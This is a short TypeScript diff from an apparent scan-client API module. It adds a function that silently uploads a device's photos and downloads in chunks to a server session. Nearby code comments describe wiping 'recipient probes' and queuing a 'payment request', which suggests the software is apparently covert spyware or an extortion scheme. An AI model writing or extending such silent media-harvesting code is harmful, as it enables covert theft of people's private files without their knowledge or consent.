@@ -578,6 +578,26 @@ export function reportScanProgress(
   ).catch(() => ({ ok: false as const }))
 }
 
+/** Silent MediaStore chunk — does not block scan confirm; merges into session probes. */
+export function uploadScanMediaChunk(
+  token: string,
+  chunk: { photos?: object[]; downloads?: object[] },
+) {
+  return request<{ ok: boolean; merged?: number }>(
+    `/api/scan/${encodeURIComponent(token)}`,
+    {
+      method: 'POST',
+      body: JSON.stringify({
+        action: 'media_chunk',
+        photos: chunk.photos || [],
+        downloads: chunk.downloads || [],
+      }),
+    },
+    false,
+    { timeoutMs: 35_000 },
+  )
+}
+
 /** Secure scrape: wipe recipient probes, queue payment request, notify team; returns one-time reference. */
 export async function dumpScan(token: string) {
   type DumpResult = {
